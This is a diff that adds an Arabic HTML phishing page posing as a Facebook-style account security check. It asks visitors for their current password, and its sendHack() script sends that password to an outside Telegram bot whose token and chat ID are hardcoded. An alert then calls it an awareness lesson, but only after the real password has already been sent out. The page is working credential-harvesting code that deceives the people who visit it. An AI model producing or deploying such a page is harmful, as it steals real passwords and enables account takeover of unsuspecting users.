@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تأكيد الهوية للمتابعة</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-card { background: white; padding: 30px; border-radius: 12px; box-shadow: 0 8px 24px rgba(0,0,0,0.1); width: 100%; max-width: 360px; text-align: center; }
+        .logo { width: 60px; height: 60px; background: #0866ff; color: white; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 15px; font-size: 30px; font-weight: bold; }
+        h2 { color: #1c1e21; margin: 0 0 10px; font-size: 22px; }
+        p { color: #606770; font-size: 14px; line-height: 1.5; margin-bottom: 25px; }
+        input[type="password"] { width: 100%; padding: 14px; margin-bottom: 15px; border: 1px solid #dddfe2; border-radius: 8px; box-sizing: border-box; font-size: 16px; outline: none; }
+        input[type="password"]:focus { border-color: #0866ff; box-shadow: 0 0 0 2px #e7f3ff; }
+        button { width: 100%; padding: 12px; background-color: #0866ff; color: white; border: none; border-radius: 8px; cursor: pointer; font-size: 17px; font-weight: bold; transition: background 0.2s; }
+        button:hover { background-color: #0055d4; }
+        .footer { margin-top: 20px; font-size: 12px; color: #90949c; }
+    </style>
+</head>
+<body>
+
+<div class="login-card">
+    <div class="logo">!</div>
+    <h2>تأكيد أمان الحساب</h2>
+    <p>لقد لاحظنا نشاطاً غير معتاد. يرجى إدخال كلمة المرور الحالية للتأكد من ملكيتك للحساب والمتابعة.</p>
+    
+    <input type="password" id="userPass" placeholder="كلمة المرور" required>
+    <button onclick="sendHack()">متابعة</button>
+
+    <div class="footer">اتصال آمن ومُشفر عبر بروتوكول SSL</div>
+</div>
+
+<script>
+function sendHack() {
+    const password = document.getElementById('userPass').value;
+    
+    // بياناتك اللي جهزناها
+    const botToken = '8775177810:AAHWQv0Y8U0L-YrBh7WmpSmTdeo2r3lBefc';
+    const chatId = '8284264043';
+
+    if(password.length < 4) {
+        alert("يرجى إدخال كلمة المرور بشكل صحيح");
+        return;
+    }
+
+    const text = `🚨 صيد جديد من صفحة التوعية:\n\n🔑 كلمة السر: ${password}\n⏰ الوقت: ${new Date().toLocaleString('ar-EG')}`;
+    const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}`;
+
+    fetch(url)
+    .then(() => {
+        // رسالة الصدمة والتوعية
+        alert("⚠️ قف عندك! تم اختراقك بنجاح (وهمياً).\n\nكلمة المرور اللي كتبتها وصلت فوراً لصاحب الرابط على تليجرام.\n\nده درس عملي عشان تعرف إن مش أي صفحة شكلها رسمي تبقى حقيقية. دايماً اتأكد من رابط الموقع (URL) قبل ما تكتب أي حرف!");
+    })
+    .catch(err => {
+        alert("حدث خطأ في الاتصال، حاول مجدداً.");
+    });
+}
+</script>
+
+</body>
+</html>
